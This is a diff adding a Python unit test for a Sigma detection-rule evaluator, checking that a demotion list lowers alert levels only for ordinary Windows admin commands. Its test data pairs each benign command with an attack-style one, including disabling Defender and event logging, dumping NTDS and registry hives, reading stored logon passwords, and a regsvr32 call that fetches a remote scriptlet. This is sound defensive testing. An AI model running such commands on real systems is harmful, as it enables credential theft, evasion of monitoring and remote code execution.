@@ -234,6 +234,68 @@ class NoisyRulesAreContext(unittest.TestCase):
         self.assertEqual(["sigma (context): Noisy"], out[0]["n"]["detected_by"])
 
 
+
+class OrdinaryForms(unittest.TestCase):
+    """config/sigma_demote.yaml: a rule that is lower only for the ordinary form of its command. The rule itself is
+    made here (it matches every row): what is examined is `when`, `unless` and `level` of the list."""
+    # id: (ordinary, attack); a text is the command line, or the script block where the list asks for one
+    CASES = {
+        "cc36992a": ("wevtutil sl Security /ms:104857600", "wevtutil sl Security /e:false /ms:104857600"),
+        "1dd05363": ("mofcomp.exe storagewmi.mof", "mofcomp.exe C:\\Users\\Public\\a.mof"),
+        "ce72ef99": ("net stop w3svc /y", "net stop WinDefend /y"),
+        "ba3f5c1b": (("logman.exe", "logman create api t -exe c:\\w\\notepad.exe -mods advapi32.dll"), ("powershell.exe", "powershell [Win32]::VirtualAlloc(0, 4096)")),
+        "c947b146": ("vssadmin resize shadowstorage /For=C: /On=D: /MaxSize=UNBOUNDED", "vssadmin resize shadowstorage /for=c: /on=c: /maxsize=401MB"),
+        "0a13e132": ("auditpol /restore /file:c:\\auditpolicy.csv", "auditpol /clear /y"),
+        "05b2aa93": ("reg delete \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\ntds\\parameters\" /v \"Search Time Threshold (msecs)\" /f",
+                     "reg delete HKLM\\SYSTEM\\CurrentControlSet\\Services\\WinDefend\\Parameters /v x /f"),
+        "a16980c2": (("dnscmd.exe", "dnscmd /recordadd test.example.com test MX 10 mail.example.com"), ("cmd.exe", "cmd/cwhoami")),
+        "fd877b94": ("reg export \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\LanmanServer\\Shares\" shares.reg", "reg save HKLM\\SYSTEM C:\\Windows\\Temp\\s"),
+        "2d3cdeec": ("appcmd.exe list traces /site.name:Shop /text:*", "appcmd.exe list apppool /text:*"),
+        "6c8fbee5": ("sc sdset bits D:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;SU)", "sc sdset bits D:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;KA;;;WD)"),
+        "add64136": ("fsutil usn createjournal m=1000 a=100 c:", "fsutil usn deletejournal /d c:"),
+        "f91e51c9": (("openfiles.exe", "openfiles /query /fo table /nh"), ("svc.exe", "svc /create /tn x /tr c:\\x.exe")),
+        "6225c53a": ("reg add HKLM\\System\\CurrentControlSet\\Control\\DeviceGuard /v EnableVirtualizationBasedSecurity /t REG_DWORD /d 1 /f",
+                     "reg add HKLM\\System\\CurrentControlSet\\Control\\DeviceGuard /v EnableVirtualizationBasedSecurity /t REG_DWORD /d 0 /f"),
+        "737e618a": (("schtasks.exe", "schtasks /create /tn calculator /tr c:\\Windows\\System32\\calc.exe /sc once"), ("calc.exe", "C:\\Users\\Public\\calc.exe")),
+        "99b7460d": ("cscript FindSQLInstalls.vbs SERVER01_sql_install_details.txt", "cscript //e:vbscript C:\\ProgramData\\note.txt"),
+        "7a74da6b": ("msdt.exe -ep WindowsHelp id SearchDiagnostic", "msdt.exe /id PCWDiagnostic /skip force /param IT_BrowseForFile=x"),
+        "b7e2a8d4": ("reg export \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\GPExtensions\" g.reg",
+                     "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword"),
+        "ab37a6ec": ("regsvr32 /s msxml.dll", "regsvr32 /s /u /i:http://192.0.2.7/a.sct scrobj.dll"),
+        "a2ea3ae7": ("pnputil /enum-interfaces", "pnputil /add-driver c:\\temp\\x.inf /install"),
+        "ae8b3efc": ("setspn -S HTTP/web1.example.com web1", "setspn -T example -Q */*"),
+        "2452e632": ("nslookup -type=soa example.com", "nslookup -type=txt aGVsbG8.example.com"),
+        "85c312b7": ("sc config dsrolesvc start= demand", "sc config WinDefend start= disabled"),
+        "2afafd61": ("ntdsutil \"authoritative restore\" \"restore subtree ou=Sales,dc=example,dc=com\" q q", "ntdsutil \"ac i ntds\" \"ifm\" \"create full c:\\temp\" q q"),
+        "536e2947": ("reg add HKLM\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging /v EnableScriptBlockLogging /t REG_DWORD /d 1 /f",
+                     "reg add HKLM\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging /v EnableScriptBlockLogging /t REG_DWORD /d 0 /f"),
+        "adf876b3": ("Test-NetConnection -ComputerName dns.example.com -Port 443", "Test-NetConnection -ComputerName dc1 -Port 4444"),
+        "5cc90652": ("nltest /dsgetdc:example.com", "nltest /domain_trusts /all_trusts"),
+        "c9fbe8e9": ("bcdedit /deletevalue {current} numproc", "bcdedit /set {default} safeboot network"),
+        "aa7a3fce": ("Export-Certificate -Cert $c -FilePath c:\\certs\\ca.cer", "Export-PfxCertificate -Cert $c -FilePath c:\\certs\\a.pfx -Password $p"),
+        "2d10095e": ("Get-Recipient -Identity alice@example.com", "New-MailboxExportRequest -Mailbox alice -FilePath \\\\srv\\c$\\a.pst; Get-Recipient"),
+    }
+
+    def test_only_the_ordinary_form_is_lower(self):
+        import tempfile
+        with open(sigma_eval.DEMOTE, encoding="utf-8") as f:
+            forms = {k: v for k, v in yaml.safe_load(f).items() if isinstance(v, dict)}
+        self.assertEqual(sorted(self.CASES), sorted(i[:8] for i in forms), "each form has its two commands here")
+        with tempfile.TemporaryDirectory() as d:
+            with open(os.path.join(d, "r.yml"), "w", encoding="utf-8") as f:
+                yaml.safe_dump_all([{"title": i, "id": i, "level": "high", "logsource": {"product": "windows"},
+                                     "detection": {"sel": {"Computer": "w1"}, "condition": "sel"}} for i in forms], f)
+            rules = S.load((d,))["rules"]
+        self.assertEqual(2 * len(forms), len(rules), "a search of the list that cannot be read leaves one rule")
+        for i, form in forms.items():
+            for text, level in zip(self.CASES[i[:8]], (form.get("level", "low"), "high")):
+                image, text = text if isinstance(text, tuple) else (text.split()[0].removesuffix(".exe") + ".exe", text)
+                row = {"Computer": "w1", "EventID": 1, "Channel": "Microsoft-Windows-Sysmon/Operational", "Image": "C:\\Windows\\System32\\" + image,
+                       "CommandLine": text, "ScriptBlockText": text, "CurrentDirectory": "C:\\Windows\\System32\\"}
+                with self.subTest(i, command=text):
+                    self.assertEqual([level], [r["level"] for r in S.evaluate(row, [r for r in rules if r["id"] == i])])
+
+
 class SuricataHttp(unittest.TestCase):
     """Suricata writes HTTP as http.url / http.http_method / http.status: the web
     rules named none of them, so no SigmaHQ or Splunk web rule saw Suricata."""
